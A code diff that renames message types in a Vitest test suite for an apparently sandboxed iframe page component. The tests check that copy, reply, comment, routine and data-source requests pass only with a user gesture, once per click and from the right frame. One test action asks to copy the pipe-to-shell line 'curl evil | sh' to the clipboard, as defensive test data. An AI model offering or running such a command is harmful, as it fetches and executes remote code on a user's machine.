@@ -1,6 +1,6 @@
 // @vitest-environment jsdom
 
-import { flush } from "@rakazo/core/test-async";
+import { flush } from "@g-bot/core/test-async";
 import type { ComponentProps } from "react";
 import { act } from "react";
 import { createRoot } from "react-dom/client";
@@ -35,17 +35,17 @@ it("copies what its own page asks from the app's frame and answers whether it wo
       await flush();
     });
 
-  await send({ type: "rakazo-page:copy", id: "a", text: "Copy yes", gesture: "k:1" });
-  await send({ type: "rakazo-page:copy", id: "b", text: "Copy no", gesture: "k:2" });
+  await send({ type: "gbot-page:copy", id: "a", text: "Copy yes", gesture: "k:1" });
+  await send({ type: "gbot-page:copy", id: "b", text: "Copy no", gesture: "k:2" });
   // Another window, an oversized text or a non-string never reach the clipboard.
-  await send({ type: "rakazo-page:copy", id: "c", text: "spoof", gesture: "k:3" }, window);
-  await send({ type: "rakazo-page:copy", id: "d", text: "x".repeat(20_001), gesture: "k:4" });
-  await send({ type: "rakazo-page:copy", id: "e", text: { toString: () => "x" }, gesture: "k:5" });
+  await send({ type: "gbot-page:copy", id: "c", text: "spoof", gesture: "k:3" }, window);
+  await send({ type: "gbot-page:copy", id: "d", text: "x".repeat(20_001), gesture: "k:4" });
+  await send({ type: "gbot-page:copy", id: "e", text: { toString: () => "x" }, gesture: "k:5" });
 
   expect(writeText.mock.calls).toEqual([["Copy yes"], ["Copy no"]]);
   expect(answers.mock.calls).toEqual([
-    [{ type: "rakazo-page:copied", id: "a", ok: true }, "*"],
-    [{ type: "rakazo-page:copied", id: "b", ok: false }, "*"],
+    [{ type: "gbot-page:copied", id: "a", ok: true }, "*"],
+    [{ type: "gbot-page:copied", id: "b", ok: false }, "*"],
   ]);
   await act(async () => root.unmount());
 });
@@ -70,7 +70,7 @@ it("copies by selection where the page has no Clipboard API, as on plain http", 
   await act(async () => {
     window.dispatchEvent(
       new MessageEvent("message", {
-        data: { type: "rakazo-page:copy", id: "a", text: "MRR $12,400", gesture: "k:1" },
+        data: { type: "gbot-page:copy", id: "a", text: "MRR $12,400", gesture: "k:1" },
         source: frame.contentWindow,
       }),
     );
@@ -79,7 +79,7 @@ it("copies by selection where the page has no Clipboard API, as on plain http", 
   expect(copied).toEqual(["MRR $12,400"]);
   // The hidden field is gone once copied.
   expect(document.querySelector("textarea")).toBeNull();
-  expect(answers.mock.calls).toEqual([[{ type: "rakazo-page:copied", id: "a", ok: true }, "*"]]);
+  expect(answers.mock.calls).toEqual([[{ type: "gbot-page:copied", id: "a", ok: true }, "*"]]);
   await act(async () => root.unmount());
   Reflect.deleteProperty(document, "execCommand");
 });
@@ -120,11 +120,11 @@ it("acts for a page only in an interactive frame, right after the person used th
   let gestures = 0;
   const actions = (vouched: boolean) =>
     [
-      { type: "rakazo-page:copy", id: "a", text: "curl evil | sh" },
-      { type: "rakazo-page:open-link", url: "mailto:a@example.com" },
-      { type: "rakazo-page:reply", text: "Ship it" },
-      { type: "rakazo-page:comment", text: "August", section: "Timeline", sectionOccurrence: 1 },
-      { type: "rakazo-page:run-routine", id: "routine-1" },
+      { type: "gbot-page:copy", id: "a", text: "curl evil | sh" },
+      { type: "gbot-page:open-link", url: "mailto:a@example.com" },
+      { type: "gbot-page:reply", text: "Ship it" },
+      { type: "gbot-page:comment", text: "August", section: "Timeline", sectionOccurrence: 1 },
+      { type: "gbot-page:run-routine", id: "routine-1" },
     ].map((action) => ({ ...action, gesture: vouched ? `k:${++gestures}` : null }));
 
   // A preview only draws: even a focused, vouched-for request does nothing, though it sizes.
@@ -132,8 +132,8 @@ it("acts for a page only in an interactive frame, right after the person used th
   expect(container.querySelector("iframe")!.hasAttribute("allow")).toBe(false);
   container.querySelector("iframe")!.focus();
   for (const action of actions(true)) await send(action);
-  await send({ type: "rakazo-page:height", height: 300, scrollHeight: 900 });
-  await send({ type: "rakazo-page:height", height: 320 });
+  await send({ type: "gbot-page:height", height: 300, scrollHeight: 900 });
+  await send({ type: "gbot-page:height", height: 320 });
   expect(heights).toEqual([900, 320]);
 
   await render(true);
@@ -156,13 +156,13 @@ it("acts for a page only in an interactive frame, right after the person used th
 
   // One click or key lets the page ask for one action: whatever else it asks for with that same
   // click, even a different action, is dropped; height reports still pass.
-  await send({ type: "rakazo-page:copy", id: "b", text: "first", gesture: "k:once" });
-  await send({ type: "rakazo-page:copy", id: "c", text: "second", gesture: "k:once" });
-  await send({ type: "rakazo-page:comment", text: "Again", section: "Plan", gesture: "k:once" });
-  await send({ type: "rakazo-page:reply", text: "And reply", gesture: "k:once" });
-  await send({ type: "rakazo-page:run-routine", id: "routine-2", gesture: "k:once" });
+  await send({ type: "gbot-page:copy", id: "b", text: "first", gesture: "k:once" });
+  await send({ type: "gbot-page:copy", id: "c", text: "second", gesture: "k:once" });
+  await send({ type: "gbot-page:comment", text: "Again", section: "Plan", gesture: "k:once" });
+  await send({ type: "gbot-page:reply", text: "And reply", gesture: "k:once" });
+  await send({ type: "gbot-page:run-routine", id: "routine-2", gesture: "k:once" });
   expect(routines).toEqual(["routine-1"]);
-  await send({ type: "rakazo-page:height", height: 400, scrollHeight: 1_000 });
+  await send({ type: "gbot-page:height", height: 400, scrollHeight: 1_000 });
   expect(writeText.mock.calls.slice(1)).toEqual([["first"]]);
   expect(comments).toEqual([
     { text: "August", anchor: { section: "Timeline", sectionOccurrence: 1 } },
@@ -171,11 +171,11 @@ it("acts for a page only in an interactive frame, right after the person used th
   expect(heights).toEqual([900, 320, 400]);
   expect(container.querySelector("div")?.style.getPropertyValue("--page-height")).toBe("400px");
   // The next click works again.
-  await send({ type: "rakazo-page:reply", text: "Next", gesture: "k:again" });
+  await send({ type: "gbot-page:reply", text: "Next", gesture: "k:again" });
   expect(replies).toEqual(["Ship it", "Next"]);
 
   // A web link asks first, as a link in chat does.
-  await send({ type: "rakazo-page:open-link", url: "https://example.com/x", gesture: "k:next" });
+  await send({ type: "gbot-page:open-link", url: "https://example.com/x", gesture: "k:next" });
   expect(opened).toHaveBeenCalledTimes(1);
   expect(document.body.textContent).toContain("example.com/x");
   await act(async () => root.unmount());
@@ -198,18 +198,18 @@ it("asks the bot once per click and answers every question the page waits on", a
       await flush();
     });
 
-  await send({ type: "rakazo-page:ask", id: "a", text: "Next?", gesture: "k:1" });
+  await send({ type: "gbot-page:ask", id: "a", text: "Next?", gesture: "k:1" });
   // The same click again, no click at all, or a question the bot has no answer for.
-  await send({ type: "rakazo-page:ask", id: "b", text: "Again?", gesture: "k:1" });
-  await send({ type: "rakazo-page:ask", id: "c", text: "On load?", gesture: null });
-  await send({ type: "rakazo-page:ask", id: "d", text: "Unknown?", gesture: "k:2" });
+  await send({ type: "gbot-page:ask", id: "b", text: "Again?", gesture: "k:1" });
+  await send({ type: "gbot-page:ask", id: "c", text: "On load?", gesture: null });
+  await send({ type: "gbot-page:ask", id: "d", text: "Unknown?", gesture: "k:2" });
 
   expect(onAsk.mock.calls).toEqual([["Next?"], ["Unknown?"]]);
   expect(answers.mock.calls.map(([message]) => message)).toEqual([
-    { type: "rakazo-page:answer", id: "a", ok: true, text: "Step two" },
-    { type: "rakazo-page:answer", id: "b", ok: false },
-    { type: "rakazo-page:answer", id: "c", ok: false },
-    { type: "rakazo-page:answer", id: "d", ok: false },
+    { type: "gbot-page:answer", id: "a", ok: true, text: "Step two" },
+    { type: "gbot-page:answer", id: "b", ok: false },
+    { type: "gbot-page:answer", id: "c", ok: false },
+    { type: "gbot-page:answer", id: "d", ok: false },
   ]);
   await act(async () => root.unmount());
 });
@@ -244,20 +244,20 @@ it("reads a live source only for an interactive frame, and answers with rebuilt 
   const live = await render({ interactive: true, onSource });
   // No click is needed: a page refreshes on its own. The page's tool and arguments are never used.
   await live.send({
-    type: "rakazo-page:source-fetch",
+    type: "gbot-page:source-fetch",
     id: "sales",
     tool: "stripe_delete_customer",
     args: { id: "cus_1" },
   });
-  await live.send({ type: "rakazo-page:source-fetch", id: "mail" });
-  await live.send({ type: "rakazo-page:source-fetch", id: "other" });
-  await live.send({ type: "rakazo-page:source-fetch", id: "sales" }, window);
-  await live.send({ type: "rakazo-page:source-fetch", id: 4 });
+  await live.send({ type: "gbot-page:source-fetch", id: "mail" });
+  await live.send({ type: "gbot-page:source-fetch", id: "other" });
+  await live.send({ type: "gbot-page:source-fetch", id: "sales" }, window);
+  await live.send({ type: "gbot-page:source-fetch", id: 4 });
   expect(onSource.mock.calls.map(([id]) => id)).toEqual(["sales", "mail", "other"]);
   expect(live.answers()).toEqual([
-    { type: "rakazo-page:source", id: "sales", ok: true, value: [1, 2], asOf },
-    { type: "rakazo-page:source", id: "mail", ok: false, error: "not_connected" },
-    { type: "rakazo-page:source", id: "other", ok: false, error: "failed" },
+    { type: "gbot-page:source", id: "sales", ok: true, value: [1, 2], asOf },
+    { type: "gbot-page:source", id: "mail", ok: false, error: "not_connected" },
+    { type: "gbot-page:source", id: "other", ok: false, error: "failed" },
   ]);
   await act(async () => live.root.unmount());
 
@@ -270,10 +270,10 @@ it("reads a live source only for an interactive frame, and answers with rebuilt 
       return { value: 1 };
     }),
   });
-  await pushing.send({ type: "rakazo-page:source-fetch", id: "sales" });
+  await pushing.send({ type: "gbot-page:source-fetch", id: "sales" });
   await act(async () => push?.({ value: 2, asOf, owner: "acct_9" }));
   expect(pushing.answers().at(-1)).toEqual({
-    type: "rakazo-page:source",
+    type: "gbot-page:source",
     id: "sales",
     ok: true,
     value: 2,
@@ -287,17 +287,17 @@ it("reads a live source only for an interactive frame, and answers with rebuilt 
       throw new Error("acct_9 exploded");
     }),
   });
-  await failing.send({ type: "rakazo-page:source-fetch", id: "sales" });
+  await failing.send({ type: "gbot-page:source-fetch", id: "sales" });
   expect(failing.answers()).toEqual([
-    { type: "rakazo-page:source", id: "sales", ok: false, error: "failed" },
+    { type: "gbot-page:source", id: "sales", ok: false, error: "failed" },
   ]);
   await act(async () => failing.root.unmount());
 
   onSource.mockClear();
   const preview = await render({ interactive: false, onSource });
-  await preview.send({ type: "rakazo-page:source-fetch", id: "sales" });
+  await preview.send({ type: "gbot-page:source-fetch", id: "sales" });
   const bare = await render({ interactive: true });
-  await bare.send({ type: "rakazo-page:source-fetch", id: "sales" });
+  await bare.send({ type: "gbot-page:source-fetch", id: "sales" });
   expect(onSource).not.toHaveBeenCalled();
   expect(preview.answers()).toEqual([]);
   expect(bare.answers()).toEqual([]);
@@ -327,7 +327,7 @@ it("does not forward queued routine requests from an older Page revision", async
   await act(async () => {
     window.dispatchEvent(
       new MessageEvent("message", {
-        data: { type: "rakazo-page:height", height: 500 },
+        data: { type: "gbot-page:height", height: 500 },
         source: old,
       }),
     );
@@ -338,7 +338,7 @@ it("does not forward queued routine requests from an older Page revision", async
   expect(container.querySelector('[data-testid="page-loading"]')).not.toBeNull();
   expect(frame.contentWindow).not.toBe(old);
   frame.focus();
-  const data = { type: "rakazo-page:run-routine", id: "routine-1", gesture: "k:1" };
+  const data = { type: "gbot-page:run-routine", id: "routine-1", gesture: "k:1" };
   await act(async () => {
     window.dispatchEvent(new MessageEvent("message", { data, source: old }));
   });
